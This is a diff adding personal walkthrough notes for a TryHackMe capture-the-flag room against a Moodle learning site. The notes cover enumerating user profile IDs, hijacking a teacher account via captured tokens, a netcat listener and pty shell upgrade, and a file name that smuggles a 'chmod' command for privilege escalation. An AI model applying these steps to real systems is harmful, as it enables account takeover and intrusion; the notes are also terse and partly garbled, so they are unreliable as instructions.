@@ -1,0 +1,38 @@
+TryHackMe Plotted-LMS:
+"All Safe Cyber Security" THM Run: https://www.youtube.com/watch?v=sHs5hpJ_CzU&list=PLF9HLVRKhzL7DQtBPOPSVez7SDdEQBvDh&index=200
+
+1. "vim '/etc/hosts';"
+i. Append the following information: f"{AttackBoxIPv4Address} plotted.thm"
+2. type into browser "plotted.thm:9020/moodle/"
+i. UserName: "0xidz"
+   Password: ""
+ OR 
+    Add User Via "test@plotted.thm"
+	(Name, Surname, City, CountryOfOrigin) VALUES ("John", "Smith", "Springfield", "United States of America")
+ii. If the latter, enumerate uri to "plotted.thm:9020/moodle/my", f"plotted.thm:9020/user/profile.php?id={int(userID)}".
+	Change userID and see what sticks Integers 1-9 are common for proofs of concept.
+iii. If (ii.), then f"plotted.thm:9020/user/profile.php?id={userID = 4}&course={courseID = 4}"
+iv. Just Monika: Attempt to use the newly gleaned Teacher Profile pane to delete from records some of the students and 
+       steal BurpSuite-Captured Webpage-Specific User-Information... 
+	a. First, create a user for enrollment on the 
+	   Teacher Panel for the newly gleaned teacher credential user access token... 
+	   (The GET Request URI specifically...) in order to use "Enrolment Options" properly. 
+	b. Next, Using said "proper" option panel, spoof credentials of teacher/ John Doe
+v. Using the J.Doe Credentials, create a web-based reverse shell and stabilize it on the Linux AttackBox
+   a. nc -nlvp $(RPORT = 4444)
+   b. Python Reverse Shell Code on www-data directory the following code injection:
+          "python3 -c 'import pty;pty.spawn('/bin/bash'); export TERM=xterm;'; clear;"
+   c. """
+       cd '/home/plot_admin/'; 
+       cat backup.py; 
+	   cd '/var/www/uploadedfiles/filedir'; 
+	   ls -lsa; 
+	   touch './"";$(chmod 777 )';
+	   cd '/home/plot_admin/';
+       ls -lsa;
+       cat user.txt;
+       	   
+	  """
+	
+	
+ 
